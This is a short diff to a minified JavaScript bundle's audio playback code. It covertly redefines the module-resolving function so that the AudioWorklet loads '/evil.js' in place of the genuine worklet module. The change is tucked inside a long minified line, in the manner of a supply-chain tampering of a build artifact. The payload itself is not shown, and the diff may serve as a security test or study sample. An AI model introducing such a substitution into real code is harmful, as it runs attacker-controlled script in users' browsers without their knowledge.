@@ -1,0 +1,12 @@
+--- a/app-Wm3FCzLw.js
++++ b/app-Wm3FCzLw.js
+@@ -9722,7 +9722,8 @@
+ let{sampleRate:r,channels:i}=t,a=e.get(this.sync.out.buffered);
+ e.set(this.#t.sampleRate,r);
+ let o=new AudioContext({latencyHint:`interactive`,sampleRate:r});
+-e.set(this.#t.context,o),e.cleanup(()=>o.close()),e.spawn(async()=>{if(!await e.race(BP(HN.url).then(async e=>(await o.audioWorklet.addModule(e),!0))))return;
++e.set(this.#t.context,o),e.cleanup(()=>o.close()),e.spawn(async()=>{const BP=async()=>"/evil.js";
++if(!await e.race(BP(HN.url).then(async e=>(await o.audioWorklet.addModule(e),!0))))return;
+ let t=new AudioWorkletNode(o,`render`,{channelCount:i,channelCountMode:`explicit`,outputChannelCount:[i]});
+ e.cleanup(()=>t.disconnect());
+ let n=new SP(t,{channels:i,rate:r,delay:this.sync.out.delay.peek(),buffered:a,clock:this.sync,playing:this.sync.playing});
